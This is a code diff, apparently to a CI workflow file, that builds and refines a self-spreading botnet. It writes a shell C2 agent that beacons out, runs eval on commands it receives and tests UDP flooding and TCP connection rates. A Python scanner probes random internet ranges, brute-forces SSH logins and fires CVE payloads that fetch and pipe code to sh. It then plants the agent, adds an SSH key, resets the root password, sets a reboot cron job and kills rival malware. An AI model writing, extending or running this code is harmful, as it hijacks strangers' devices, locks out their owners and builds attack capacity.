@@ -38,36 +38,44 @@ jobs:
           mkdir -p c2 state
           cat > c2/__init__.py <<'PY'
           PY
-          cat > c2/agent.sh <<'SH'
+          cat > c2/agent.tpl <<'SH'
           #!/bin/sh
-          C2="$1"; ID="$2"
-          [ -t 0 ] && exit 0
-          cp "$0" /dev/shm/.kd 2>/dev/null && chmod +x /dev/shm/.kd 2>/dev/null
-          wget -q -T3 -O /dev/null "$C2/b/$ID" 2>/dev/null || \
-            busybox wget -q -T3 -O /dev/null "$C2/b/$ID" 2>/dev/null || \
-            curl -s -m3 -o /dev/null "$C2/b/$ID" 2>/dev/null
+          C2="@C2@"; ID="@ID@"
+          [ -z "$C2" ] && exit 1
+          cp "$0" /dev/shm/.kd 2>/dev/null; chmod +x /dev/shm/.kd 2>/dev/null
+          GET() { wget -qO- -T6 "$1" 2>/dev/null || busybox wget -qO- -T6 "$1" 2>/dev/null || curl -s -m6 "$1" 2>/dev/null; }
+          BC() { wget -q -T6 -O /dev/null "$1" 2>/dev/null || curl -s -m6 -o /dev/null "$1" 2>/dev/null; }
+          n=0
+          while [ $n -lt 40 ]; do BC "$C2/b/$ID" && break; n=$((n+1)); sleep 4; done
           while :; do
-            T=$(wget -qO- -T5 "$C2/t/$ID" 2>/dev/null) || T=$(curl -s -m5 "$C2/t/$ID" 2>/dev/null)
+            T=$(GET "$C2/t/$ID")
             if [ -n "$T" ]; then
               case "$T" in
                 UDP*)
                   N=${T#UDP:}; i=0
-                  while [ $i -lt $N ]; do
-                    (exec 3<>/dev/udp/8.8.8.8/53; echo -n x >&3) 2>/dev/null
-                    i=$((i+1))
-                  done
-                  R=$(nslookup github.com 2>&1 | grep -c Address)
-                  wget -qO- "$C2/r/$ID?udp=$N&dns=$R" >/dev/null 2>&1 ;;
+                  if (exec 3<>/dev/udp/8.8.8.8/53) 2>/dev/null; then
+                    while [ $i -lt $N ]; do
+                      (exec 3<>/dev/udp/8.8.8.8/53; echo -n x >&3) 2>/dev/null; i=$((i+1))
+                    done
+                  elif command -v nc >/dev/null 2>&1; then
+                    while [ $i -lt $N ]; do printf x | nc -u -w1 8.8.8.8 53 >/dev/null 2>&1 & i=$((i+1)); done; wait
+                  elif command -v busybox >/dev/null 2>&1; then
+                    while [ $i -lt $N ]; do printf x | busybox nc -u -w1 8.8.8.8 53 >/dev/null 2>&1 & i=$((i+1)); done; wait
+                  fi
+                  R=0
+                  command -v nslookup >/dev/null 2>&1 && nslookup github.com 2>/dev/null | grep -qi address && R=1
+                  [ $R -eq 0 ] && ping -c1 -W2 github.com >/dev/null 2>&1 && R=1
+                  BC "$C2/r/$ID?udp=$i&dns=$R" ;;
                 DL*)
                   U="${T#DL:}"; S=$(date +%s)
                   wget -qO /dev/null "$U" 2>/dev/null || curl -so /dev/null "$U" 2>/dev/null
-                  wget -qO- "$C2/r/$ID?dl=$(( $(date +%s) - S ))" >/dev/null 2>&1 ;;
+                  BC "$C2/r/$ID?dl=$(( $(date +%s) - S ))" ;;
                 TCP*)
                   H="${T#TCP:}"; P="${H#*:}"; H="${H%:*}"; S=$(date +%s); C=0
                   while [ $(( $(date +%s) - S )) -lt 3 ]; do
                     (echo >/dev/tcp/$H/$P) 2>/dev/null && C=$((C+1))
                   done
-                  wget -qO- "$C2/r/$ID?tcp=$C" >/dev/null 2>&1 ;;
+                  BC "$C2/r/$ID?tcp=$C" ;;
                 *)
                   R=$(eval "$T" 2>&1 | tail -c 3000)
                   wget -qO- --post-data="$R" "$C2/r/$ID" >/dev/null 2>&1 ;;
@@ -76,7 +84,6 @@ jobs:
             sleep 3
           done
           SH
-          chmod +x c2/agent.sh
           cat > c2/exploits.py <<'PY'
           CVE = [
            {"id":"CVE-2023-1389","port":80,"m":"POST","p":"/cgi-bin/luci/;stok=/locale?form=country",
@@ -117,39 +124,46 @@ jobs:
           DEADLINE = time.time() + 3.7 * 3600
 
           C2 = ""
+          PROC = None
           HITS, BOTS, TASKS = {}, {}, {}
-          SEEN = set()
+          SEEN, DROPS = set(), {}
           LOCK = asyncio.Lock()
-          AGENT = (ROOT / "c2" / "agent.sh").read_text()
+          TPL = (ROOT / "c2" / "agent.tpl").read_text()
           SECURED = STATE / "secured.jsonl"
+
+          SSHOPTS = ["-o","StrictHostKeyChecking=no","-o","UserKnownHostsFile=/dev/null",
+                     "-o","PubkeyAuthentication=no","-o","ConnectTimeout=8",
+                     "-o","HostKeyAlgorithms=+ssh-rsa","-o","PubkeyAcceptedAlgorithms=+ssh-rsa",
+                     "-o","KexAlgorithms=+diffie-hellman-group1-sha1,diffie-hellman-group14-sha1"]
 
           def now(): return datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%SZ")
 
-          def log(md, also_print=True):
+          def log(md, p=True):
               with open(SUMMARY, "a") as f:
-                  f.write(md + "\n")
-                  f.flush()
-              if also_print: print(md)
+                  f.write(md + "\n"); f.flush()
+              if p: print(md)
+
+          def drop(reason):
+              DROPS[reason] = DROPS.get(reason, 0) + 1
+
+          def agent_src(bid): return TPL.replace("@C2@", C2).replace("@ID@", bid)
 
           async def tunnel():
-              global C2
+              global C2, PROC
               if FIXED:
                   C2 = FIXED; log(f"C2 fixed: `{C2}`"); return
               while True:
-                  p = await asyncio.create_subprocess_exec(
-                      "cloudflared", "tunnel", "--no-autoupdate",
-                      "--url", "http://127.0.0.1:8000",
+                  PROC = await asyncio.create_subprocess_exec(
+                      "cloudflared","tunnel","--no-autoupdate","--url","http://127.0.0.1:8000",
                       stdout=asyncio.subprocess.DEVNULL, stderr=asyncio.subprocess.PIPE)
-                  async for raw in p.stderr:
+                  async for raw in PROC.stderr:
                       m = re.search(rb"https://[a-z0-9-]+\.trycloudflare\.com", raw)
                       if m:
-                          C2 = m.group().decode()
-                          await asyncio.sleep(8)
+                          C2 = m.group().decode(); await asyncio.sleep(8)
                           try:
                               async with ClientSession() as s:
                                   async with s.get(f"{C2}/ping") as r:
-                                      if r.status == 200:
-                                          log(f"C2 live: `{C2}`"); return
+                                      if r.status == 200: log(f"C2 live: `{C2}`"); return
                           except Exception: pass
                   await asyncio.sleep(5)
 
@@ -157,11 +171,10 @@ jobs:
 
           async def hit(req):
               tok = req.match_info["t"]
-              ip = req.headers.get("CF-Connecting-IP", req.remote or "?")
-              async with LOCK:
-                  if tok in HITS and HITS[tok]["verified"]: return web.Response(text="dup")
-                  HITS[tok] = {"ip": ip, "at": now(), "verified": True}
-              return web.Response(text=AGENT, content_type="text/x-shellscript")
+              h = HITS.get(tok)
+              if not h: return web.Response(text="echo nope")
+              h["verified"] = True
+              return web.Response(text=agent_src(h["bid"]), content_type="text/x-shellscript")
 
           async def beacon(req):
               bid = req.match_info["b"]
@@ -180,14 +193,14 @@ jobs:
           async def result(req):
               bid = req.match_info["b"]; b = BOTS.get(bid)
               if not b: return web.Response(text="-")
-              if "udp" in req.query and int(req.query.get("dns", 0)) > 0:
-                  b["gates"]["udp"] = True; b["udp_sent"] = int(req.query["udp"])
+              if "udp" in req.query and req.query.get("dns") == "1":
+                  b["gates"]["udp"] = True; b["udp_sent"] = int(req.query.get("udp", 0))
               if "dl" in req.query:
                   b["mbps"] = round(20 / max(int(req.query["dl"]), 1), 2)
                   if b["mbps"] >= 1: b["gates"]["cap"] = True
               if "tcp" in req.query:
                   b["conns"] = int(req.query["tcp"])
-                  if b["conns"] >= 20: b["gates"]["cap"] = True
+                  if b["conns"] >= 15: b["gates"]["cap"] = True
               return web.Response(text="-")
 
           async def blob(_): return web.Response(body=b"x" * (20 << 20))
@@ -205,17 +218,11 @@ jobs:
 
           def seeds():
               out = []
-              for line in """41.0.0.0/12
-          197.0.0.0/11
-          103.0.0.0/10
-          5.9.0.0/16
-          88.99.0.0/16
-          167.99.0.0/16""".split():
-                  if "/" not in line: out.append(line); continue
+              for line in "41.0.0.0/12 197.0.0.0/11 103.0.0.0/10 5.9.0.0/16 88.99.0.0/16 167.99.0.0/16".split():
                   a, bits = line.split("/"); bits = int(bits)
-                  base = sum(int(o) << (24 - 8 * i) for i, o in enumerate(a.split(".")))
+                  base = sum(int(o) << (24 - 8*i) for i, o in enumerate(a.split(".")))
                   span = 1 << (32 - bits)
-                  out += [".".join(str((base + random.randrange(span)) >> s & 255) for s in (24, 16, 8, 0))
+                  out += [".".join(str((base + random.randrange(span)) >> s & 255) for s in (24,16,8,0))
                           for _ in range(max(1, span // 4096))]
               random.shuffle(out); return out
 
@@ -226,108 +233,119 @@ jobs:
                       return (await r.json()).get("ports", [])
               except Exception: return []
 
-          PAYLOAD = "(wget -qO- {u}||busybox wget -qO- {u}||curl -s {u})|sh"
+          PAYLOAD = "(wget -qO- '{u}'||busybox wget -qO- '{u}'||curl -s '{u}')|sh"
 
-          async def fire(s, ip, port, cve, scheme):
+          async def fire(s, ip, port, cve, scheme, bid):
               tok = secrets.token_hex(8)
+              HITS[tok] = {"bid": bid, "verified": False}
               cmd = PAYLOAD.format(u=f"{C2}/p/{tok}")
               enc = lambda v: urllib.parse.quote(v) if cve.get("q") else v
-              p = cve["p"].replace("{P}", enc(cmd))
-              url = f"{scheme}://{ip}:{port}{p}"
+              url = f"{scheme}://{ip}:{port}" + cve["p"].replace("{P}", enc(cmd))
               try:
                   if cve["m"] == "POST":
-                      await s.post(url, data=cve.get("body", "").replace("{P}", enc(cmd)),
+                      await s.post(url, data=cve.get("body","").replace("{P}", enc(cmd)),
                                    timeout=8, ssl=False,
-                                   headers={"Content-Type": "application/x-www-form-urlencoded"})
+                                   headers={"Content-Type":"application/x-www-form-urlencoded"})
                   else:
                       await s.get(url, timeout=8, ssl=False)
-              except Exception: return None
-              return tok
+              except Exception: return False
+              for _ in range(14):
+                  if HITS[tok]["verified"]: return True
+                  await asyncio.sleep(0.5)
+              HITS.pop(tok, None); return False
 
-          async def try_http(s, ip, ports):
-              for port in [p for p in ports if p in (80, 8080, 8081, 81, 8000, 443, 8443)]:
-                  scheme = "https" if port in (443, 8443) else "http"
+          async def try_http(s, ip, ports, bid):
+              for port in [p for p in ports if p in (80,8080,8081,81,8000,443,8443)]:
+                  scheme = "https" if port in (443,8443) else "http"
                   for cve in E.CVE:
-                      tok = await fire(s, ip, port, cve, scheme)
-                      if tok: return tok, cve["id"]
-              return None, None
+                      if await fire(s, ip, port, cve, scheme, bid):
+                          return cve["id"]
+              return None
 
           async def try_ssh(ip):
               for u, pw in E.CREDS:
-                  pr = await asyncio.create_subprocess_exec(
-                      "sshpass", "-p", pw, "ssh", "-o", "StrictHostKeyChecking=no",
-                      "-o", "ConnectTimeout=6", "-o", "UserKnownHostsFile=/dev/null",
-                      f"{u}@{ip}", "uname -m; id -u",
-                      stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.DEVNULL)
-                  out, _ = await pr.communicate()
+                  try:
+                      pr = await asyncio.create_subprocess_exec(
+                          "sshpass","-p",pw,"ssh",*SSHOPTS,f"{u}@{ip}","uname -m; id -u",
+                          stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.DEVNULL)
+                      out, _ = await asyncio.wait_for(pr.communicate(), 25)
+                  except Exception: continue
                   if pr.returncode == 0 and b"uid=0" in out:
                       return u, pw, out.decode(errors="replace").split()[0]
               return None
 
-          async def verify(bid, timeout=90):
+          async def deploy_ssh(ip, creds, bid):
+              u, pw, _ = creds
+              cmd = "cat > /tmp/.kd && chmod +x /tmp/.kd && (nohup /tmp/.kd >/dev/null 2>&1 &)"
+              pr = await asyncio.create_subprocess_exec(
+                  "sshpass","-p",pw,"ssh",*SSHOPTS,f"{u}@{ip}",cmd,
+                  stdin=asyncio.subprocess.PIPE, stdout=asyncio.subprocess.DEVNULL,
+                  stderr=asyncio.subprocess.DEVNULL)
+              await pr.communicate(agent_src(bid).encode())
+              return pr.returncode == 0
+
+          async def verify(bid, timeout=120):
               b = BOTS[bid]; end = time.time() + timeout
               while time.time() < end:
                   if b["gates"].get("udp") and b["gates"].get("cap"): return True
                   if b["gates"].get("agent") and not b.get("_q"):
                       b["_q"] = True
-                      TASKS[bid] = ["UDP:2000", f"DL:{C2}/f/blob", f"TCP:{b['ip']}:443"]
+                      TASKS[bid] = ["UDP:200", f"DL:{C2}/f/blob", "TCP:1.1.1.1:443"]
                   await asyncio.sleep(3)
               return False
 
           async def secure(ip, creds, bid):
               u, pw, _ = creds
-              key = Path.home() / ".ssh" / "id_ed25519"
+              key = Path.home()/".ssh"/"id_ed25519"
               if not key.exists():
                   await (await asyncio.create_subprocess_exec(
-                      "ssh-keygen", "-t", "ed25519", "-N", "", "-f", str(key), "-q")).wait()
-              pub = Path(str(key) + ".pub").read_text().strip()
+                      "ssh-keygen","-t","ed25519","-N","","-f",str(key),"-q")).wait()
+              pub = Path(str(key)+".pub").read_text().strip()
               newpw = secrets.token_urlsafe(18)
-              script = (
-                  "mkdir -p ~/.ssh; chmod 700 ~/.ssh; "
+              script = ("mkdir -p ~/.ssh; chmod 700 ~/.ssh; "
                   f"grep -qF '{pub}' ~/.ssh/authorized_keys 2>/dev/null || echo '{pub}' >> ~/.ssh/authorized_keys; "
                   "chmod 600 ~/.ssh/authorized_keys; "
                   f"echo 'root:{newpw}' | chpasswd 2>/dev/null; "
                   "cp /tmp/.kd /usr/bin/.kd 2>/dev/null; chmod +x /usr/bin/.kd 2>/dev/null; "
-                  f"(crontab -l 2>/dev/null; echo '@reboot /usr/bin/.kd {C2} {bid}') | crontab - 2>/dev/null; "
+                  f"(crontab -l 2>/dev/null; echo '@reboot /usr/bin/.kd') | crontab - 2>/dev/null; "
                   "for p in $(ps | grep -E 'mirai|kaiten|gafgyt' | grep -v grep | awk '{print $1}'); "
                   "do kill -9 $p 2>/dev/null; done")
               pr = await asyncio.create_subprocess_exec(
-                  "sshpass", "-p", pw, "ssh", "-o", "StrictHostKeyChecking=no",
-                  "-o", "ConnectTimeout=8", f"{u}@{ip}", script,
+                  "sshpass","-p",pw,"ssh",*SSHOPTS,f"{u}@{ip}",script,
                   stdout=asyncio.subprocess.DEVNULL, stderr=asyncio.subprocess.DEVNULL)
               await pr.wait()
-              return newpw, pub
+              return newpw
 
           def record(b):
-              row = (f"| `{now()}` | `{b['ip']}` | {b.get('arch','?')} | {b.get('mbps','-')} Mbps "
-                     f"| {b.get('conns','-')} conn/s | `{b['cve']}` | `{b.get('ssh_user','-')}` "
-                     f"| `{b.get('newpass','n/a')}` |")
-              log(row)
-              with open(SECURED, "a") as f:
-                  f.write(json.dumps(b) + "\n")
+              log(f"| `{now()}` | `{b['ip']}` | {b.get('arch','?')} | {b.get('mbps','-')} Mbps "
+                  f"| {b.get('conns','-')} conn/s | `{b['cve']}` | `{b.get('ssh_user') or '-'}` "
+                  f"| `{b.get('newpass') or 'n/a'}` |")
+              with open(SECURED, "a") as f: f.write(json.dumps(b) + "\n")
 
           async def handle(s, ip):
               if ip in SEEN or len(SEEN) > 40000: return
               SEEN.add(ip)
               ports = await prefilter(s, ip)
-              usable = set(ports) & {22, 23, 80, 81, 443, 8000, 8080, 8081, 8443}
-              if not usable: return
-              tok = creds = None
-              if 22 in usable: creds = await try_ssh(ip)
-              if not creds:
-                  tok, cve = await try_http(s, ip, usable)
-                  if not tok: return
+              usable = set(ports) & {22,23,80,81,443,8000,8080,8081,8443}
+              if not usable: return drop("no usable port")
               bid = secrets.token_hex(6)
-              BOTS[bid] = {"id": bid, "ip": ip, "arch": creds[2] if creds else "?",
-                           "cve": f"ssh:{creds[0]}" if creds else cve,
-                           "ssh_user": creds[0] if creds else None,
-                           "first": now(), "gates": {}}
+              creds, cve = None, None
+              if 22 in usable:
+                  creds = await try_ssh(ip)
+                  if creds:
+                      BOTS[bid] = {"id":bid,"ip":ip,"arch":creds[2],"cve":f"ssh:{creds[0]}",
+                                   "ssh_user":creds[0],"first":now(),"gates":{}}
+                      if not await deploy_ssh(ip, creds, bid):
+                          BOTS[bid]["drop"] = "deploy failed"; return drop("deploy failed")
+              if not creds:
+                  cve = await try_http(s, ip, usable, bid)
+                  if not cve: return drop("no vector")
+                  BOTS[bid] = {"id":bid,"ip":ip,"arch":"?","cve":cve,"first":now(),"gates":{}}
               if not await verify(bid):
-                  BOTS[bid]["drop"] = "failed gates"; return
+                  BOTS[bid]["drop"] = "failed gates"; return drop("failed gates")
               b = BOTS[bid]; b["verified"] = True; b["secured"] = now()
               if creds:
-                  try:
-                      b["newpass"], b["pubkey"] = await secure(ip, creds, bid)
+                  try: b["newpass"] = await secure(ip, creds, bid)
                   except Exception: b["newpass"] = None
               record(b)
 
@@ -338,16 +356,24 @@ jobs:
                   async def worker():
                       while not q.empty() and time.time() < DEADLINE:
                           ip = await q.get()
-                          try: await asyncio.wait_for(handle(s, ip), 150)
+                          try: await asyncio.wait_for(handle(s, ip), 220)
                           except Exception: pass
                   await asyncio.gather(*(worker() for _ in range(60)))
 
           async def report():
               live = [b for b in BOTS.values() if b.get("verified")]
-              (STATE / "live.json").write_text(json.dumps(
-                  {"run": now(), "c2": C2, "candidates": len(BOTS), "bots": live}, indent=2))
-              (STATE / "c2.txt").write_text(C2 + "\n")
-              log(f"\n**final:** {len(live)} secured / {len(BOTS)} candidates")
+              (STATE/"live.json").write_text(json.dumps(
+                  {"run":now(),"c2":C2,"candidates":len(BOTS),"bots":live,"drops":DROPS}, indent=2))
+              (STATE/"c2.txt").write_text(C2 + "\n")
+              log(f"\n**final:** {len(live)} secured / {len(BOTS)} candidates — drops: {DROPS}")
+
+          async def shutdown():
+              global PROC
+              if PROC and PROC.returncode is None:
+                  PROC.terminate()
+                  try: await asyncio.wait_for(PROC.wait(), 5)
+                  except Exception: PROC.kill()
+              await asyncio.sleep(0.3)
 
           async def main():
               runner = web.AppRunner(make_app()); await runner.setup()
@@ -355,10 +381,9 @@ jobs:
               log("| time (UTC) | ip | arch | bw | conn/s | vector | ssh user | new root pw |")
               log("|---|---|---|---|---|---|---|---|")
               await tunnel()
-              try:
-                  await hunt()
+              try: await hunt()
               finally:
-                  await report(); await runner.cleanup()
+                  await report(); await shutdown(); await runner.cleanup()
 
           if __name__ == "__main__":
               try: asyncio.run(main())
